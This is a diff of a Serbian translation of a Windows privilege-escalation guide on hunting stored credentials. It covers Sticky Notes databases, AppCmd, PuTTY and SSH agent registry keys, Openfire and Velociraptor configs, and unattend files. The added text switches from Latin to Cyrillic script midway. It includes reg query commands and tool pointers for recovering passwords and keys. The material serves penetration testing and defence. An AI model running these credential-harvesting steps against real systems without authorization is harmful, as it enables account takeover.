+**Izvezi profila Remote Desktop Plus** mogu biti čitljivi i u korisničkim direktorijumima ili deljenoj administrativnoj fascikli. Zastareli izvoz `profiles.xml` sadrži unose `Data/Profile` sa elementima `ProfileName`, `Password` i `Secure`. Neprazan element lozinke smatrajte tragom do akreditiva, ali ga nemojte ispisivati niti pretpostavljati da je u otvorenom tekstu: [proizvođač navodi](https://www.donkz.nl/) da zaštita profila može biti vezana za nalog i računar na kojima je profil kreiran ili podešena manje strogo. Potvrdite poreklo datoteke i uslove oporavka pre nego što se oslonite na nju.
 
 ### <span class="translation-source-anchor" id="sticky-notes"></span>Lepljive beleške
 
-Ljudi često koriste aplikaciju StickyNotes na Windows radnim stanicama da **čuvaju lozinke** i druge informacije, ne shvatajući da je reč o datoteci baze podataka. Ova datoteka se nalazi na putanji `C:\Users\<user>\AppData\Local\Packages\Microsoft.MicrosoftStickyNotes_8wekyb3d8bbwe\LocalState\plum.sqlite` i uvek je vredi potražiti i pregledati.
+Ljudi često koriste aplikaciju Sticky Notes na Windows radnim stanicama da **sačuvaju lozinke** i druge informacije, ne shvatajući da je u pitanju datoteka baze podataka. Ova datoteka se nalazi na `C:\Users\<user>\AppData\Local\Packages\Microsoft.MicrosoftStickyNotes_8wekyb3d8bbwe\LocalState\plum.sqlite` i uvek vredi potražiti je i pregledati.
 
-Ljudi ponekad čuvaju lozinke i druge informacije u aplikacijama za lepljive beleške. Microsoftova paketna aplikacija Sticky Notes obično čuva beleške na putanji `C:\Users\<user>\AppData\Local\Packages\Microsoft.MicrosoftStickyNotes_8wekyb3d8bbwe\LocalState\plum.sqlite`; starije ili drugačije aplikacije mogu koristiti druga skladišta u korisničkom profilu, uključujući LevelDB. Utvrdite koja je aplikacija instalirana i koji format skladištenja koristi pre nego što odsustvo SQLite datoteke protumačite kao odsustvo beležaka.
+Ljudi ponekad čuvaju lozinke i druge informacije u aplikacijama za lepljive beleške. Microsoftova upakovana aplikacija Sticky Notes obično čuva beleške na lokaciji `C:\Users\<user>\AppData\Local\Packages\Microsoft.MicrosoftStickyNotes_8wekyb3d8bbwe\LocalState\plum.sqlite`; starije ili druge aplikacije mogu koristiti druga skladišta u korisničkom profilu, uključujući LevelDB. Identifikujte instaliranu aplikaciju i format skladištenja pre nego što odsustvo SQLite datoteke protumačite kao odsustvo beleški.
 
-Ako Sticky Notes koristi SQLite evidentiranje sa upisom unapred, kopija same datoteke `plum.sqlite` može izostaviti nedavno potvrđene beleške. Sačuvajte odgovarajuću datoteku `plum.sqlite-wal` uz konzistentnu kopiju baze podataka i uključite `plum.sqlite-shm` kada je dostupna; indeks deljene memorije može se ponovo izgraditi, ali WAL je deo trajnog stanja baze podataka. Pogledajte [SQLite dokumentaciju o WAL-u](https://www.sqlite.org/wal.html). Beleška koja sadrži ime naloga ili lozinku samo je trag za pronalaženje kredencijala: zasebno proverite nalog, dozvoljeni pristup i ponovnu upotrebu lozinke. Šifrovani zapis iz menadžera lozinki dodatno zahteva stvarni ključ za dešifrovanje i tumačenje specifično za aplikaciju pre nego što može da potvrdi mogućnost prijavljivanja sa višim privilegijama.
+Ako Sticky Notes koristi SQLite zapisivanje unapred (WAL), sama kopija datoteke `plum.sqlite` može izostaviti nedavno potvrđene beleške. Sačuvajte odgovarajuću datoteku `plum.sqlite-wal` uz doslednu kopiju baze podataka i uključite `plum.sqlite-shm` ako je dostupna; indeks deljene memorije može ponovo da se izgradi, ali WAL je deo trajnog stanja baze podataka. Pogledajte [SQLite dokumentaciju o WAL-u](https://www.sqlite.org/wal.html). Beleška koja sadrži ime naloga ili lozinku samo je trag do akreditiva: zasebno proverite nalog, dozvoljeni pristup i ponovnu upotrebu lozinke. Za zapis u upravljaču lozinkama koji je šifrovan potrebni su i njegov stvarni ključ za dešifrovanje i tumačenje specifično za aplikaciju da bi mogao da potvrdi prijavu sa višim privilegijama.
 
 ### AppCmd.exe
 
-**Imajte u vidu da za otkrivanje lozinki pomoću AppCmd.exe morate biti Administrator i raditi na visokom nivou integriteta.**\
+**Imajte na umu da je za oporavak lozinki iz AppCmd.exe neophodno da budete administrator i da program pokrenete sa nivoom visokog integriteta.**\
 **AppCmd.exe** se nalazi u direktorijumu `%systemroot%\system32\inetsrv\`.\
-Ako ova datoteka postoji, moguće je da su neki **kredencijali** konfigurisani i da se mogu **otkriti**.
+Ako ova datoteka postoji, moguće je da su konfigurisani neki **akreditivi** koji se mogu **oporaviti**.
 
-Ovaj kod je preuzet iz [**PowerUP**](https://github.com/PowerShellMafia/PowerSploit/blob/master/Privesc/PowerUp.ps1):
+Ovaj kôd je izdvojen iz [**PowerUP**](https://github.com/PowerShellMafia/PowerSploit/blob/master/Privesc/PowerUp.ps1):
 
 ```bash
 function Get-ApplicationHost {
@@ -1619,8 +1619,8 @@ function Get-ApplicationHost {
 
 ### SCClient / SCCM
 
-Proverite da li `C:\Windows\CCM\SCClient.exe` postoji .\
-Instalacioni programi se **pokreću sa SYSTEM privilegijama**, a mnogi su podložni **DLL Sideloading-u (informacije sa** [**https://github.com/enjoiz/Privesc**](https://github.com/enjoiz/Privesc)**).**
+Proverite da li postoji `C:\Windows\CCM\SCClient.exe`.\
+Instalacioni programi se **pokreću sa SYSTEM privilegijama**, mnogi su podložni **DLL bočnom učitavanju (informacije sa** [**https://github.com/enjoiz/Privesc**](https://github.com/enjoiz/Privesc)**).**
 
 ```bash
 $result = Get-WmiObject -Namespace "root\ccm\clientSDK" -Class CCM_Application -Property * | select Name,SoftwareVersion
@@ -1628,79 +1628,79 @@ if ($result) { $result }
 else { Write "Not Installed." }
 ```
 
-## <span class="translation-source-anchor" id="datoteke-i-registrator-akreditivi"></span><span class="translation-source-anchor" id="files-and-registry-credentials"></span>Datoteke i registar (akreditivi)
+## <span class="translation-source-anchor" id="files-and-registry-credentials"></span>Datoteke i registar (akreditivi)
 
-### <span class="translation-source-anchor" id="artefakti-akreditiva-alata-za-podršku-u-registratoru"></span><span class="translation-source-anchor" id="support-tool-registry-credential-artifacts"></span>Tragovi akreditiva alata za udaljenu podršku u registru
+### <span class="translation-source-anchor" id="support-tool-registry-credential-artifacts"></span>Artefakti akreditiva u registru alata za podršku
 
-Neke starije instalacije alata za udaljenu podršku čuvaju nazive vrednosti povezanih sa lozinkama pod fiksnim ključevima registra aplikacije. Na primer, kod TeamViewer-a je `SecurityPasswordAES` označavao konfigurisanu statičku lozinku za sesiju u verzijama pre 9, prema [objašnjenju ključeva registra koje je objavio proizvođač](https://community.teamviewer.com/English/discussion/82264/specification-on-cve-2019-18988). Naziv vrednosti je samo polazna tačka za proveru: pre procene tog akreditiva proverite instaliranu verziju, podatke vrednosti koje je moguće pročitati, format i trenutno ponašanje autentifikacije. Prelazak sa lozinke za udaljenu podršku na Windows nalog sa višim privilegijama dodatno zahteva da se ista lozinka zaista koristi i da postoji ovlašćenje za taj nalog. Ne uključujte šifrovani tekst i otkrivene lozinke u izlaz rutinskog nabrajanja.
+Neke starije instalacije za daljinsku podršku čuvaju nazive vrednosti povezane sa lozinkama pod fiksnim ključevima registra aplikacije. Na primer, TeamViewer-ov `SecurityPasswordAES` označavao je konfigurisanu statičku lozinku sesije u verzijama starijim od 9, prema [objašnjenju proizvođača o ključu registra](https://community.teamviewer.com/English/discussion/82264/specification-on-cve-2019-18988). Oznaka u nazivu vrednosti samo je povod za proveru: pre procene tih akreditiva proverite instaliranu verziju, čitljivost podataka vrednosti, format i trenutno ponašanje pri autentifikaciji. Za prelazak sa lozinke za daljinsku podršku na Windows nalog sa višim privilegijama dodatno je potrebno da se lozinka zaista ponovo koristi i da postoji ovlašćenje za taj nalog. Izbegavajte da u uobičajeni izlaz popisivanja uključujete šifrovani tekst i oporavljene lozinke.
 
 ### <span class="translation-source-anchor" id="shared-spreadsheets-with-protected-sheets"></span>Deljene tabele sa zaštićenim listovima
 
-Ako sumnjate da dostupna deljena radna sveska sadrži podatke o nalozima, razlikujte **šifrovanje datoteke** od zaštite radnog lista ili skrivenih kolona. [Microsoft navodi](https://support.microsoft.com/en-us/excel/protection-and-security-in-excel) da zaštita radnog lista kontroliše uređivanje i nije bezbednosna funkcija; ona sama po sebi ne znači da je sadržaj radne sveske šifrovan. Pregledajte samo ovlašćeno dostupne, relevantne datoteke i izbegavajte ispisivanje mogućih tajni tokom opsežnog nabrajanja. Putanja `.xlsx` koju je moguće pročitati, zaštićen list ili skrivena kolona sami po sebi ne dokazuju da akreditivi postoje niti da bilo koji nalog ima više privilegije; zasebno proverite stvarne podatke i trenutna prava naloga.
+Ako se sumnja da čitljiva deljena radna sveska sadrži podatke o nalozima, razlikujte **šifrovanje datoteke** od zaštite radnog lista ili skrivenih kolona. [Microsoft navodi](https://support.microsoft.com/en-us/excel/protection-and-security-in-excel) da zaštita radnog lista kontroliše uređivanje i nije bezbednosna funkcija; ona sama po sebi ne dokazuje da je sadržaj radne sveske šifrovan. Pregledajte samo relevantne datoteke za koje ste ovlašćeni i izbegavajte ispisivanje mogućih tajni tokom opsežnog popisivanja. Sama putanja do čitljive datoteke `.xlsx`, zaštićeni list ili skrivena kolona ne dokazuju da akreditivi postoje niti da bilo koji nalog ima veće privilegije; zasebno proverite stvarne podatke i trenutna prava naloga.
 
-### <span class="translation-source-anchor" id="sačuvane-zakrpe-izmena-ci-servera"></span><span class="translation-source-anchor" id="ci-server-retained-change-patches"></span>Sačuvane zakrpe izmena na CI serveru
+### <span class="translation-source-anchor" id="ci-server-retained-change-patches"></span>Zadržane zakrpe izmena na CI serveru
 
-CI server može da sačuva dostavljene izmene izvornog koda u svom direktorijumu podataka čak i po završetku build-a. [TeamCity dokumentuje](https://www.jetbrains.com/help/teamcity/teamcity-data-directory.html) `system/changes` kao mesto za čuvanje izmena pri udaljenom pokretanju; direktorijum podataka može biti konfigurisan i ne mora se nalaziti pod `ProgramData`. Zakrpa koju je moguće pročitati može sačuvati uklonjene ili dodate reference na datoteku sa akreditivima, ključ za šifrovanje ili skriptu koja koristi oboje. Na primer, za PowerShell tok rada sa `ConvertTo-SecureString -Key` potreban je AES ključ, kao i šifrovani niz; [Microsoft dokumentuje](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.security/convertfrom-securestring) da se ključ zadaje zasebno. Najpre pregledajte samo nazive dostupnih zakrpa, a zatim, uz odgovarajuće ovlašćenje, pregledajte relevantan sadržaj bez ispisivanja tajni u izlaz rutinskog nabrajanja. Putanja zakrpe, šifrovana vrednost ili referenca na ključ sami po sebi ne dokazuju postojanje važećeg akreditiva niti pristupa sa višim privilegijama. Ograničite ACL-ove direktorijuma podataka i ne unosite tajne u izmene za build.
+CI server može da zadrži poslate izmene izvornog koda u svom direktorijumu podataka i nakon završetka izgradnje. [TeamCity navodi](https://www.jetbrains.com/help/teamcity/teamcity-data-directory.html) `system/changes` kao lokaciju za čuvanje izmena pri daljinskom pokretanju; direktorijum podataka može da se podesi i ne mora da bude u okviru lokacije `ProgramData`. Čitljiva zakrpa može da sačuva uklonjene ili dodate reference na datoteku sa akreditivima, ključ za šifrovanje ili skriptu koja koristi oba. Na primer, PowerShell tok rada `ConvertTo-SecureString -Key` zahteva AES ključ, kao i šifrovani niz; [Microsoft u svojoj dokumentaciji navodi](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.security/convertfrom-securestring) da se ključ dostavlja zasebno. Najpre pregledajte samo nazive zakrpa kojima možete da pristupite, a zatim, uz ovlašćenje, proverite relevantan sadržaj, bez ispisivanja tajni u uobičajenom izlazu enumeracije. Sama putanja zakrpe, šifrovana vrednost ili referenca na ključ ne dokazuju da su akreditivi važeći niti da je pristup višem nivou privilegija moguć. Ograničite ACL-ove direktorijuma sa podacima i nemojte uključivati tajne u izmene za verzionisanje.
 
-### <span class="translation-source-anchor" id="prilagođeno-menjanje-lozinke-lokalnog-administratora"></span><span class="translation-source-anchor" id="custom-local-administrator-password-rotation"></span>Prilagođena rotacija lozinke lokalnog administratora
+### <span class="translation-source-anchor" id="custom-local-administrator-password-rotation"></span>Prilagođeno menjanje lozinke lokalnog administratora
 
-Sopstveni program za rotaciju lozinki može čuvati šifrovanu lozinku lokalnog administratora u lokalnom servisu, dok akreditive za svoje skladište podataka drži u čitljivoj datoteci `.env` ili pored izvršne datoteke programa za ažuriranje. Zajedno pregledajte zakazani zadatak tog programa, nalog, ACL-ove konfiguracije, servis koji osluškuje i dozvole za skladište podataka. Skladištu podataka dostupnom samo preko loopback interfejsa i dalje može pristupiti lokalni korisnik koji ima važeće akreditive, ali sama autentifikacija ne dokazuje da ima dozvolu da čita relevantne zapise. Ako su početna vrednost za šifrovanje ili materijal ključa dostupni pored šifrovanog teksta, pregledajte tačan način izvođenja ključa pre nego što se pouzdate u šifrovanje. Šema koja deterministički izvodi AES ključ iz izložene početne vrednosti pomoću Go paketa [`math/rand`](https://pkg.go.dev/math/rand) nije pogodna za zaštitu te lozinke; Go dokumentacija navodi da taj paket nije primeren za generisanje slučajnih vrednosti u bezbednosno osetljivim slučajevima. Pre nego što otkrivenu lozinku smatrate putem za eskalaciju privilegija, potvrdite da je i dalje važeća i da pripada nalogu iz lokalne grupe Administrators. Zakazani zadatak, putanja `.env` ili šifrovani blok podataka sami po sebi ne dokazuju nijedan od tih uslova. Ne uključujte lozinke i materijal ključa u izlaz rutinskog nabrajanja.
+Interno razvijen alat za rotaciju lozinki može da čuva šifrovanu lozinku lokalnog administratora u lokalnoj usluzi, a da akreditive za skladište podataka drži u čitljivoj datoteci `.env` ili pored binarne datoteke programa za ažuriranje. Zajedno proverite zakazani zadatak programa za ažuriranje, nalog, ACL-ove konfiguracije, priključak za osluškivanje i dozvole za skladište podataka. Skladištu podataka dostupnom samo preko loopback interfejsa i dalje može da pristupi lokalni korisnik sa važećim akreditivima, ali sama autentifikacija ne dokazuje da korisnik ima dozvolu za čitanje relevantnih zapisa. Ako su seme za šifrovanje ili materijal ključa dostupni pored šifrovanog teksta, pre nego što se pouzdate u šifrovanje proverite tačan postupak izvođenja ključa. Šema koja deterministički izvodi AES ključ iz izložene semenske vrednosti pomoću Go paketa [`math/rand`](https://pkg.go.dev/math/rand) nije prikladna za zaštitu te lozinke; Go u dokumentaciji navodi da taj paket nije namenjen slučajnim vrednostima za bezbednosno osetljivu upotrebu. Pre nego što oporavljenu lozinku smatrate putem za eskalaciju privilegija, proverite da li je aktuelna i da li pripada nalogu iz lokalne grupe Administrators. Zakazani zadatak, putanja do datoteke `.env` ili šifrovani blob sami po sebi ne dokazuju nijedan od tih uslova. Nemojte ispisivati lozinke i materijal ključa u uobičajenom izlazu enumeracije.
 
-Za upravljanje lozinkama lokalnih administratora koristite [Windows LAPS](https://learn.microsoft.com/en-us/windows-server/identity/laps/laps-concepts-overview). Njegovo skladište zasnovano na direktorijumu ili platformi Entra i kontrole pristupa razlikuju se od prilagođenog lokalnog skladišta podataka; [Elasticsearch uloge](https://www.elastic.co/guide/en/elasticsearch/reference/current/authorization.html/) takođe određuju da li autentifikovani korisnik skladišta podataka može da čita određeni indeks.
+Za upravljanje lozinkama lokalnog administratora koristite [Windows LAPS](https://learn.microsoft.com/en-us/windows-server/identity/laps/laps-concepts-overview). Njegova kontrola pristupa i skladištenje u direktorijumu ili u usluzi Entra razlikuju se od prilagođenog lokalnog skladišta podataka; [Elasticsearch uloge](https://www.elastic.co/guide/en/elasticsearch/reference/current/authorization.html/) takođe određuju da li autentifikovani korisnik skladišta podataka može da čita određeni indeks.
 
-### <span class="translation-source-anchor" id="arhive-dodataka-java-servera-i-ponovna-upotreba-akreditiva"></span><span class="translation-source-anchor" id="java-server-plugin-archives-and-credential-reuse"></span>Arhive pluginova Java servera i ponovna upotreba akreditiva
+### <span class="translation-source-anchor" id="java-server-plugin-archives-and-credential-reuse"></span>Arhive dodataka za Java servere i ponovna upotreba akreditiva
 
-Neki pluginovi Java servera distribuiraju se kao JAR arhive u serverovom direktorijumu `plugins`. Prilagođeni plugin koji je moguće pročitati može sadržati konfiguraciju ili bajtkod sa ugrađenim akreditivom servisa. Pregledajte arhivu samo kada ste za to ovlašćeni i ne uključujte otkrivene tajne u izlaz rutinskog nabrajanja. Sama putanja plugina ne dokazuje da tajna postoji, a otkrivena lozinka servisa vodi do viših privilegija samo ako važi i za nalog sa višim privilegijama. Proverite relevantne ACL-ove datoteka i zamenite ponovo korišćene akreditive zasebnim tajnama. Za raspored direktorijuma pogledajte [PaperMC vodič za instaliranje pluginova](https://docs.papermc.io/paper/adding-plugins/), a za sadržaj arhiva [Oracle dokumentaciju za JAR](https://docs.oracle.com/javase/8/docs/technotes/guides/jar/index.html).
+Neki dodaci za Java servere distribuiraju se kao JAR arhive u direktorijumu servera `plugins`. Čitljiv prilagođeni dodatak može da sadrži konfiguraciju ili bajtkod sa ugrađenim akreditivom usluge. Arhivu pregledajte samo uz ovlašćenje i nemojte ispisivati pronađene tajne u uobičajenom izlazu enumeracije. Sama putanja do dodatka ne dokazuje da tajna postoji, a oporavljena lozinka usluge vodi do viših privilegija samo ako važi i za nalog sa višim privilegijama. Proverite ACL-ove relevantnih datoteka i zamenite ponovo upotrebljene akreditive različitim tajnama. Погледајте [PaperMC-ово упутство за инсталацију додатака](https://docs.papermc.io/paper/adding-plugins/) да бисте сазнали распоред директоријума и [Oracle-ову документацију о JAR датотекама](https://docs.oracle.com/javase/8/docs/technotes/guides/jar/index.html) за садржај архива.
 
-### <span class="translation-source-anchor" id="akreditivi-ugrađene-baze-podataka-openfire-a"></span><span class="translation-source-anchor" id="openfire-embedded-database-credentials"></span>Akreditivi ugrađene baze podataka u Openfire-u
+### <span class="translation-source-anchor" id="openfire-embedded-database-credentials"></span>Акредитиви за уграђену базу података Openfire-а
 
-Openfire instalacija koja koristi ugrađenu bazu podataka može čuvati `openfire.script` pod `Openfire\embedded-db`. Ako trenutni nalog može da je pročita, zajedno pregledajte zapise `OFUSER` i svojstvo `passwordKey`. Openfire-ova [dokumentacija o dobavljaču korisnika](https://download.igniterealtime.org/openfire/docs/latest/documentation/javadoc/org/jivesoftware/openfire/user/DefaultUserProvider.html) navodi da se lozinke mogu čuvati kao običan tekst ili šifrovane ključem koji se nalazi u tom svojstvu. Otkrivena lozinka je značajna za eskalaciju privilegija samo ako i dalje važi za identitet sa višim privilegijama; sam naziv datoteke ne dokazuje ni pristup za čitanje ni ponovnu upotrebu akreditiva. Putanja je polazna tačka za pregled, zato ne uključujte sadržaj baze podataka i akreditive u izlaz rutinskog nabrajanja.
+Openfire инсталација која користи уграђену базу података може да чува `openfire.script` у директоријуму `Openfire\embedded-db`. Ако тренутни налог може да га прочита, прегледајте заједно записе `OFUSER` и својство `passwordKey`. У [документацији о добављачу корисника](https://download.igniterealtime.org/openfire/docs/latest/documentation/javadoc/org/jivesoftware/openfire/user/DefaultUserProvider.html) за Openfire наводи се да се лозинке могу чувати у обичном тексту или шифровати кључем наведеним у том својству. Повраћена лозинка је релевантна за ескалацију само ако је и даље важећа за идентитет са већим привилегијама; само име датотеке не доказује ни приступ за читање ни поновну употребу акредитива. Путања је назнака за попис, зато садржај базе података и акредитиве изоставите из уобичајеног излаза пописа.
 
-Zasebna datoteka `Openfire\conf\openfire.xml` može otkriti konfigurisane portove administrativne konzole i interfejs za koji je vezana čak i kada se koristi spoljna baza podataka. Openfire često vezuje administrativnu konzolu za loopback interfejs; lokalni nalog i dalje može da pristupi toj adresi ako servis osluškuje. Zajedno proverite servis koji zaista osluškuje, ovlašćenu administratorsku ulogu, pravila za otpremanje pluginova i identitet Openfire servisa. Administrator koji može da instalira plugin može omogućiti da se kod plugina izvršava u kontekstu servisa, koji može imati veoma visoke privilegije kada se servis izvršava kao LocalSystem. Poklapanje lozinke naloga ili čitljiva putanja konfiguracije sami po sebi ne dokazuju pristup administrativnoj konzoli niti izvršavanje koda. Pogledajte proizvođačev [vodič za instalaciju i upravljanje pluginovima](https://download.igniterealtime.org/openfire/docs/latest/documentation/install-guide.html) i [svojstvo API-ja za otpremanje pluginova](https://download.igniterealtime.org/openfire/docs/latest/documentation/javadoc/org/jivesoftware/admin/servlet/PluginServlet.html).
+Одвојена датотека `Openfire\conf\openfire.xml` може да открије конфигурисане портове и интерфејс за повезивање администраторске конзоле, чак и када се користи спољна база података. Openfire обично повезује администраторску конзолу са loopback интерфејсом; то и даље омогућава локалном налогу да приступи адреси ако је слушалац покренут. Заједно проверите стварни слушалац, овлашћену администраторску улогу, смернице за отпремање додатака и идентитет Openfire услуге. Администратор који може да инсталира додатак може да покрене његов код у контексту услуге; то може подразумевати високе привилегије када се услуга покреће као LocalSystem. Подударање лозинке налога или читљива путања до конфигурације сами по себи не доказују приступ администраторској конзоли нити извршавање кода. Погледајте [упутство произвођача за инсталацију и управљање додацима](https://download.igniterealtime.org/openfire/docs/latest/documentation/install-guide.html) и [својство API-ја за отпремање додатака](https://download.igniterealtime.org/openfire/docs/latest/documentation/javadoc/org/jivesoftware/admin/servlet/PluginServlet.html).
 
-### <span class="translation-source-anchor" id="forensic-management-server-configuration"></span>Konfiguracija servera za forenzičko upravljanje
+### <span class="translation-source-anchor" id="forensic-management-server-configuration"></span>Конфигурација сервера за форензичко управљање
 
-Konfiguracije Velociraptor servera, često nazvane `server.config.yaml`, mogu sadržati `CA.private_key` internog CA. Ako korisnik sa nižim privilegijama može da pročita taj ključ, možda može da izda API klijentski sertifikat. Da li to vodi do viših privilegija zavisi od korisničkih uloga na serveru, dostupnosti API-ja i identiteta pod kojim se izvršava server ili ciljni agent. Klijentska konfiguracija sadrži drugačiji materijal; njeno pronalaženje ne znači da postoji pristup CA servera. U nekim instalacijama privatni ključ CA čuva se van mreže, pa ni čitljiva konfiguracija servera ne mora sadržati ključ za potpisivanje.
+Конфигурације сервера Velociraptor-а, које се обично зову `server.config.yaml`, могу да садрже `CA.private_key` интерног CA-а. Ако корисник са нижим привилегијама може да прочита тај кључ, можда ће моћи да генерише сертификат клијента API-ја. Да ли то доводи до виших привилегија зависи од корисничких улога на серверу, доступности API-ја и идентитета под којим се покреће сервер или циљни агент. Конфигурација клијента садржи другачије податке; њено проналажење не доказује приступ CA-у сервера. У неким окружењима приватни кључ CA-а чува се ван мреже, па читљива конфигурација сервера можда неће садржати ни кључ за потписивање.
 
-Na Windows serveru pregledajte ACL **serverske** konfiguracije u instalacionom direktorijumu i svih zaštićenih rezervnih kopija. Jedna moguća lokacija je `%ProgramFiles%\VelociraptorServer\server.config.yaml`; ako se razlikuje, koristite putanju konfigurisanu za servis. Potvrdite da trenutni identitet može da pročita datoteku i da je `CA.private_key` zaista prisutan. Izbegavajte ispisivanje privatnog ključa u logove ili izlaz nabrajanja. Proizvođačev postupak `config api_client` koristi CA ključ za izdavanje klijentskog sertifikata, ali je potrebna i odgovarajuća uloga na serveru; njeno kreiranje ili menjanje može zahtevati pristup skladištu podataka za pisanje ili ponovno pokretanje. Postojeći privilegovani identitet na serveru može pružiti put do viših privilegija čak i kada to pisanje nije dostupno. API upiti sa pravima za izvršavanje pokreću se u odgovarajućem kontekstu servera ili agenta, koji može imati veoma visoke privilegije.
+На Windows серверу проверите ACL конфигурације **сервера** у инсталационом директоријуму и свих заштићених резервних копија. Једна могућа локација је `%ProgramFiles%\VelociraptorServer\server.config.yaml`; ако се разликује, користите путању конфигурисану за услугу. Потврдите да тренутни идентитет може да прочита датотеку и да је `CA.private_key` заиста присутан. Избегавајте исписивање приватног кључа у евиденцијама или излазу пописа. Ток рада продавца `config api_client` користи CA кључ за издавање клијентског сертификата, али је потребна и активна улога на серверу; њено креирање или мењање може захтевати приступ за упис у складиште података или поновно покретање. Постојећи привилеговани идентитет сервера може да пружи алтернативни пут чак и када ти уписи нису доступни. API упити са правима за извршавање покрећу се у контексту одговарајућег сервера или агента, који може имати веома високе привилегије.
 
-Zaštitite konfiguraciju servera i rezervne kopije restriktivnim ACL-ovima, držite CA ključ za potpisivanje van mreže gde god je moguće i ograničite API uloge i pristup servisu koji osluškuje. Pogledajte [Velociraptor API dokumentaciju](https://docs.velociraptor.app/docs/server_automation/server_api/) i [smernice za bezbednosnu konfiguraciju](https://docs.velociraptor.app/docs/deployment/security/).
+Заштитите конфигурацију сервера и резервне копије рестриктивним ACL-овима, држите CA кључ за потписивање ван мреже кад год је то могуће и ограничите API улоге и приступ слушаоцима. Погледајте [Velociraptor API документацију](https://docs.velociraptor.app/docs/server_automation/server_api/) и [смернице за безбедносну конфигурацију](https://docs.velociraptor.app/docs/deployment/security/).
 
-### <span class="translation-source-anchor" id="putty-creds"></span>PuTTY akreditivi
+### <span class="translation-source-anchor" id="putty-creds"></span>Putty акредитиви
 
 ```bash
 reg query "HKCU\Software\SimonTatham\PuTTY\Sessions" /s | findstr "HKEY_CURRENT_USER HostName PortNumber UserName PublicKeyFile PortForwardings ConnectionSharing ProxyPassword ProxyUsername" #Check the values saved in each session, user/password could be there
 ```
 
-Solar-PuTTY je zaseban menadžer sesija. Njegovo izvorno šifrovano skladište može se nalaziti na `%APPDATA%\SolarWinds\FreeTools\Solar-PuTTY\data.dat`, dok izvezena rezervna kopija sesija može imati naziv `sessions-backup.dat` i biti sačuvana na drugom mestu. [SolarWindsov vodič za izvoz](https://thwack.solarwinds.com/discussion/comment/115591) navodi da su izvezene datoteke šifrovane lozinkom i da mogu sadržati sesije, ključeve, skripte, oznake i odnose; njegov [forum za podršku](https://thwack.solarwinds.com/discussion/4520/saved-session-lost) navodi gde se nalazi izvorno skladište. Prvo proverite dozvole za pristup datotekama i putanje. Pronalaženje bilo koje od tih datoteka ne otkriva njenu lozinku niti dokazuje da su sačuvani pristupni podaci i dalje važeći ili da omogućavaju više privilegije.
+Solar-PuTTY је засебан менаџер сесија. Његова изворна шифрована датотека може бити на локацији `%APPDATA%\SolarWinds\FreeTools\Solar-PuTTY\data.dat`, док резервна копија извезене сесије може имати назив `sessions-backup.dat` и бити сачувана на другој локацији. [Водич за извоз компаније SolarWinds](https://thwack.solarwinds.com/discussion/comment/115591) наводи да су извози шифровани лозинком и да могу да садрже сесије, кључеве, скрипте, ознаке и односе; њихов [форум за подршку](https://thwack.solarwinds.com/discussion/4520/saved-session-lost) наводи локацију изворне датотеке. Најпре проверите дозволе за датотеке и путање. Проналажење било које од тих датотека не открива њену лозинку нити доказује да су сачувани акредитиви и даље важећи или да имају веће привилегије.
 
-### <span class="translation-source-anchor" id="putty-ssh-host-keys"></span>Putty SSH ključevi hostova
+### <span class="translation-source-anchor" id="putty-ssh-host-keys"></span>Putty SSH кључеви хоста
 
 ```
 reg query HKCU\Software\SimonTatham\PuTTY\SshHostKeys\
 ```
 
-### <span class="translation-source-anchor" id="ssh-keys-in-registry"></span>SSH ključevi u registru
+### <span class="translation-source-anchor" id="ssh-keys-in-registry"></span>SSH кључеви у регистру
 
-SSH privatni ključevi mogu se čuvati u ključu registra `HKCU\Software\OpenSSH\Agent\Keys`, pa bi trebalo da proverite da li se tamo nalazi nešto zanimljivo:
+SSH приватни кључеви могу бити сачувани унутар кључа регистра `HKCU\Software\OpenSSH\Agent\Keys`, па би требало да проверите има ли тамо нечег занимљивог:
 
 ```bash
 reg query 'HKEY_CURRENT_USER\Software\OpenSSH\Agent\Keys'
 ```
 
-Ako pronađete bilo kakav unos na toj putanji, verovatno je reč o sačuvanom SSH ključu. Čuva se u šifrovanom obliku, ali se može lako dešifrovati pomoću [https://github.com/ropnop/windows_sshagent_extract](https://github.com/ropnop/windows_sshagent_extract).\
-Više informacija o ovoj tehnici možete pronaći ovde: [https://blog.ropnop.com/extracting-ssh-private-keys-from-windows-10-ssh-agent/](https://blog.ropnop.com/extracting-ssh-private-keys-from-windows-10-ssh-agent/)<sup>[[37]](#references)</sup>
+Ако пронађете неки унос на тој путањи, вероватно је реч о сачуваном SSH кључу. Чува се шифрован, али се лако може дешифровати помоћу [https://github.com/ropnop/windows_sshagent_extract](https://github.com/ropnop/windows_sshagent_extract).\
+Више информација о овој техници потражите овде: [https://blog.ropnop.com/extracting-ssh-private-keys-from-windows-10-ssh-agent/](https://blog.ropnop.com/extracting-ssh-private-keys-from-windows-10-ssh-agent/)<sup>[[37]](#references)</sup>
 
-Ako servis `ssh-agent` nije pokrenut i želite da se automatski pokreće pri podizanju sistema, pokrenite:
+Ако услуга `ssh-agent` није покренута и желите да се аутоматски покреће при покретању система, покрените:
 
 ```bash
 Get-Service ssh-agent | Set-Service -StartupType Automatic -PassThru | Start-Service
 ```
 
 > [!TIP]
-> Izgleda da ova tehnika više ne funkcioniše. Pokušao sam da napravim nekoliko SSH ključeva, dodam ih pomoću `ssh-add` i prijavim se na računar putem SSH-a. Registarski ključ HKCU\Software\OpenSSH\Agent\Keys ne postoji, a procmon nije zabeležio upotrebu `dpapi.dll` tokom autentifikacije asimetričnim ključem.
+> Изгледа да ова техника више није важећа. Покушао сам да направим SSH кључеве, додам их помоћу `ssh-add` и пријавим се путем SSH-а на машину. Регистар HKCU\Software\OpenSSH\Agent\Keys не постоји, а Procmon није забележио коришћење `dpapi.dll` током асиметричне аутентификације кључем.
 
-### <span class="translation-source-anchor" id="datoteke-za-automatsku-instalaciju"></span><span class="translation-source-anchor" id="unattended-files"></span>Datoteke za nenadziranu instalaciju
+### <span class="translation-source-anchor" id="unattended-files"></span>Датотеке за ненадгледану инсталацију
 
 ```
 C:\Windows\sysprep\sysprep.xml
@@ -1717,9 +1717,9 @@ C:\unattend.inf
 dir /s *sysprep.inf *sysprep.xml *unattended.xml *unattend.xml *unattend.txt 2>nul
 ```
 
-Ove datoteke možete potražiti i pomoću **metasploit** modula: _post/windows/gather/enum_unattend_
+Ове датотеке можете потражити и помоћу алатке **metasploit**: _post/windows/gather/enum_unattend_
 
-Primer sadržaja:
+Пример садржаја:
 
 ```xml
